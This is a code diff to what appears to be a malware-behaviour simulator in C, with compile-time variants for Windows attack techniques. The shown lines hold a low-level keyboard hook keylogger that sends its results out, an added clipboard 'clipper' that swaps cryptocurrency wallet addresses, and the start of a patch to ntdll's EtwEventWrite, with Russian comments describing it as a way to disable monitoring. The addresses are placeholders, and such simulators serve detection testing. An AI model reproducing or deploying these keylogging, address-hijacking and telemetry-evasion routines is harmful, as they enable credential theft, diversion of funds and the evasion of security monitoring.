@@ -95,6 +95,14 @@ static int act(void) {
 #elif defined(SIM_keylog)
 static LRESULT CALLBACK cbk(int a, WPARAM b, LPARAM c) { return CallNextHookEx(0, a, b, c); }
 static int act(void) { SetWindowsHookExW(WH_KEYBOARD_LL, cbk, GetModuleHandleW(0), 0); for (int i = 0; i < 400; i++) { GetAsyncKeyState(i & 255); Sleep(10); } send_out(); return 0; }
+#elif defined(SIM_clipper)
+static int act(void) {                       /* подменяет адрес кошелька в буфере обмена */
+    if (!OpenClipboard(0)) return 5; HANDLE h = GetClipboardData(CF_UNICODETEXT); wchar_t *t = h ? GlobalLock(h) : 0; if (!t) return 6;
+    int eth = t[0] == L'0', trx = t[0] == L'T'; GlobalUnlock(h);
+    HGLOBAL n = GlobalAlloc(GMEM_MOVEABLE, 200); wchar_t *d = GlobalLock(n); int k = eth ? 42 : trx ? 34 : 42;
+    for (int i = 0; i < k; i++) d[i] = L'a'; if (eth) { d[0] = L'0'; d[1] = L'x'; } else if (trx) d[0] = L'T'; else { d[0] = L'b'; d[1] = L'c'; d[2] = L'1'; } d[k] = 0;
+    GlobalUnlock(n); EmptyClipboard(); SetClipboardData(CF_UNICODETEXT, n); CloseClipboard(); return 0;
+}
 #elif defined(SIM_patch)
 static int act(void) {                       /* правит код системной библиотеки в своей памяти: так отключают слежку */
     unsigned char *f = (unsigned char *)GetProcAddress(GetModuleHandleW(L"ntdll.dll"), "EtwEventWrite"); DWORD o;
